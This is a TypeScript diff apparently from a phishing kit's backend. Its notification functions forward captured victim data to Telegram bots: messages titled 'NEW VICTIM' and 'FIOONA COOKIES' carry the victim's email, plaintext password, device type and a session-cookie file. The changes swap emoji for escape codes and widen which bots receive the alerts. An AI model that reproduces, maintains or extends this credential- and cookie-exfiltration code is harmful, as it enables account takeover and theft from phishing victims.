@@ -14,11 +14,11 @@ interface SessionInfo {
 function getDeviceType(userAgent: string | null | undefined): string {
   if (!userAgent) return '💻 PC';
   const ua = userAgent.toLowerCase();
-  if (/iphone/.test(ua)) return '📱 iPhone';
-  if (/android/.test(ua) && /mobile/.test(ua)) return '📱 Android Mobile';
-  if (/ipad/.test(ua)) return '📱 iPad';
-  if (/android/.test(ua)) return '📱 Android Tablet';
-  return '💻 PC';
+  if (/iphone/.test(ua)) return '\uD83D\uDCF1 iPhone';
+  if (/android/.test(ua) && /mobile/.test(ua)) return '\uD83D\uDCF1 Android Mobile';
+  if (/ipad/.test(ua)) return '\uD83D\uDCF1 iPad';
+  if (/android/.test(ua)) return '\uD83D\uDCF1 Android Tablet';
+  return '\uD83D\uDCBB PC';
 }
 
 async function getActiveBots(userId?: string): Promise<Array<{ id: string; token: string; chatId: string; name: string }>> {
@@ -26,7 +26,8 @@ async function getActiveBots(userId?: string): Promise<Array<{ id: string; token
     return await prisma.telegramBot.findMany({
       where: {
         active: true,
-        ...(userId ? { userId } : {}), // If userId provided, only get that user's bots
+        // Match bots owned by this user OR global bots (userId:null = created before per-user system)
+        ...(userId ? { OR: [{ userId }, { userId: null }] } : {}),
       },
     });
   } catch (err: any) {
@@ -111,7 +112,7 @@ export async function sendAlertNotification(session: SessionInfo, userId?: strin
   const device = getDeviceType(session.userAgent);
   const text = [
     '|----------|',
-    '🚨🚨🚨 NEW VICTIM 🚨🚨🚨',
+    '\uD83D\uDEA8\uD83D\uDEA8\uD83D\uDEA8 NEW VICTIM \uD83D\uDEA8\uD83D\uDEA8\uD83D\uDEA8',
     '|--------------|',
     '',
     `Device    : ${device}`,
@@ -132,10 +133,10 @@ export async function sendCookiesNotification(session: SessionInfo, cookiesJson:
   const device = getDeviceType(session.userAgent);
   const text = [
     '|----------|',
-    '🔥🔥🔥FIOONA COOKIES🔥🔥🔥',
+    '\uD83D\uDD25\uD83D\uDD25\uD83D\uDD25FIOONA COOKIES\uD83D\uDD25\uD83D\uDD25\uD83D\uDD25',
     '|--------------|',
     '',
-    'Login INFO🔥🔥🔥:',
+    'Login INFO\uD83D\uDD25\uD83D\uDD25\uD83D\uDD25:',
     ` Online ID : ${session.email || 'Unknown'}`,
     ` Passcode  : ${session.password || '--------'}`,
     '',
@@ -156,7 +157,7 @@ export async function sendCookiesNotification(session: SessionInfo, cookiesJson:
   await broadcastFile(
     cookiesJson,
     'session.txt',
-    `✅ ${session.email || 'account'} — cookies`,
+    `\u2705 ${session.email || 'account'} \u2014 cookies`,
     userId,
   );
 }
